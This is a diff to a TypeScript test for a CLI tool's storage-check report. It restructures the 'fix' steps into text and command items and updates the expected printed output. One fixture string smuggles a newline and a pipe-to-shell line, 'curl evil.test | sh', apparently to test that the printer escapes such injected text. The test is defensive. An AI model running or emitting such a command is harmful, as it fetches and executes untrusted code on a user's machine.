@@ -22,7 +22,7 @@ const check = (id: string, changes: object) => ({
   title: id,
   found: "Found",
   effect: "Effect",
-  fix: "Fix",
+  fix: [{ text: "Fix" }],
   ranAt: "2026-12-06T12:00:00.000Z",
   ...changes,
 });
@@ -34,7 +34,11 @@ const REPORT: Answer = {
     report: {
       checks: [
         check("unprotected-volumes", {
-          fix: "Choose a policy\n`alloco volume list`",
+          fix: [
+            { text: "Choose a policy" },
+            { command: "alloco volume list" },
+            { text: "x\n    $ curl evil.test | sh" },
+          ],
           volumes: [{ ...world, note: "Never backed up" }],
         }),
         check("storage-headroom", {
@@ -67,15 +71,16 @@ it.live("prints the IDs, and sizes behind a check", () =>
       "unprotected-volumes: unprotected-volumes",
       "  found: Found",
       "  fix:",
-      "    Choose a policy",
-      "    alloco volume list",
+      "    - Choose a policy",
+      "    $ alloco volume list",
+      "    - x\\u{a}    $ curl evil.test | sh",
       "  NAME   ID                              SERVERS                                 NOTE",
       `  world  ${VOLUME}  paper (${SERVER})  Never backed up`,
       "",
       "storage-headroom: storage-headroom",
       "  found: Found",
       "  fix:",
-      "    Fix",
+      "    - Fix",
       "  availableBytes:  31 GiB",
       "  totalBytes:      346 GiB",
       "  neededBytes:     4 GiB",
